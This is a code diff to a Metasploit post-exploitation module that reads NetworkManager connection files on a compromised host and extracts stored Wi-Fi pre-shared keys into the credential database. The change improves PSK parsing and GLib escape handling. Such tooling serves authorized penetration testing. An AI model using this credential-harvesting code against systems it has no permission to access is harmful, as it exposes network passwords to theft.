@@ -40,6 +40,13 @@ class MetasploitModule < Msf::Post
     datastore['DIR']
   end
 
+  # NetworkManager writes GLib key files, which escape backslashes, leading spaces and control characters
+  # https://docs.gtk.org/glib/struct.KeyFile.html
+  def unescape_keyfile_value(value)
+    escapes = { 's' => ' ', 't' => "\t", 'n' => "\n", 'r' => "\r", '\\' => '\\' }
+    value.gsub(/\\([stnr\\])/) { escapes[Regexp.last_match(1)] }
+  end
+
   def extract_psk_from_file(path)
     return if path.blank?
 
@@ -49,11 +56,10 @@ class MetasploitModule < Msf::Post
     return if data.blank?
 
     data.each_line do |l|
-      next unless l.starts_with?('psk=')
+      psk = l.chomp[/\Apsk\s*=\s*(.*)\z/, 1]
+      next if psk.blank?
 
-      psk = l.split('=')[1].strip
-
-      return psk unless psk.blank?
+      return unescape_keyfile_value(psk)
     end
 
     nil
@@ -77,9 +83,14 @@ class MetasploitModule < Msf::Post
       'Indent' => 1
     })
 
+    # Rex::Text::Table strips whitespace from cells, so keep the exact PSKs for the credentials
+    psks = {}
     connection_files.each do |f|
       psk = extract_psk_from_file("#{connections_directory}/#{f}")
-      tbl << [f, psk] unless psk.blank?
+      next if psk.blank?
+
+      psks[f] = psk
+      tbl << [f, psk]
     end
 
     if tbl.rows.empty?
@@ -99,9 +110,7 @@ class MetasploitModule < Msf::Post
 
     print_good("Credentials stored in: #{p}")
 
-    tbl.rows.each do |cred|
-      user = cred[0] # AP name
-      password = cred[1]
+    psks.each do |user, password|
       create_credential(
         workspace_id: myworkspace_id,
         origin_type: :session,
